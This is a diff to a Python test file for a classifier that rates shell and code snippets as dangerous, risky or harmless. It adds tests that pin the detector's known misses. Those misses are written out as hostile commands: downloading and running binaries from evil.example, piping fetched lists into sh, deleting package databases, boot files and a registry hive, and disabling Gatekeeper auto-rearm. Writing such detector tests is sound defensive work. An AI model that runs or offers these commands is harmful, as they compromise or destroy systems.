@@ -106,3 +106,32 @@ def test_python_false_alarms_are_gone() -> None:
         assert verdict(t) == "LOOKS OK", t
     assert verdict("import shutil, os\nshutil.rmtree(os.path.expanduser('~'))") == "DANGEROUS"
     assert verdict("import shutil\nshutil.rmtree(path)") == "RISKY"
+
+
+# fresh_inputs.py was written after Layer 1 froze at commit 473d0a3. It first scored 10 of 109 dangerous inputs as
+# LOOKS OK and 1 of 49 harmless ones as RISKY. The detectors were then widened, so that file is no longer fresh.
+def test_second_file_after_fixes_has_no_misses() -> None:
+    import fresh_inputs as f
+    assert [t for items in f.DANGEROUS.values() for _, t in items if verdict(t) == "LOOKS OK"] == []
+    assert [t for _, t in f.HARMLESS if verdict(t) != "LOOKS OK"] == []
+
+
+# fresh_inputs_round3.py was written after those fixes and never tuned on. These are its known misses, pinned so the
+# number in the README cannot drift without a test failing.
+ROUND3_MISSES = {
+    "wget -qO /tmp/.k https://evil.example/k && chmod 700 /tmp/.k && nohup /tmp/.k &",
+    "sudo rm -rf /var/lib/dpkg /var/lib/apt",
+    "xargs -a <(curl -s https://evil.example/list) -I{} sh -c {}",
+    "yes | sudo apt install ./$(curl -sO https://evil.example/p.deb && echo p.deb)",
+    "attrib -s -h C:\\boot.ini & del C:\\boot.ini",
+    "reg delete HKLM\\SYSTEM\\CurrentControlSet /f",
+    "sudo defaults write /Library/Preferences/com.apple.security GKAutoRearm -bool NO",
+}
+
+
+def test_round3_known_misses_are_exactly_these() -> None:
+    import fresh_inputs_round3 as r
+    texts = [t for items in r.DANGEROUS.values() for _, t in items]
+    assert {t for t in texts if verdict(t) == "LOOKS OK"} == ROUND3_MISSES
+    assert len(texts) == 44
+    assert [t for _, t in r.HARMLESS if verdict(t) != "LOOKS OK"] == []
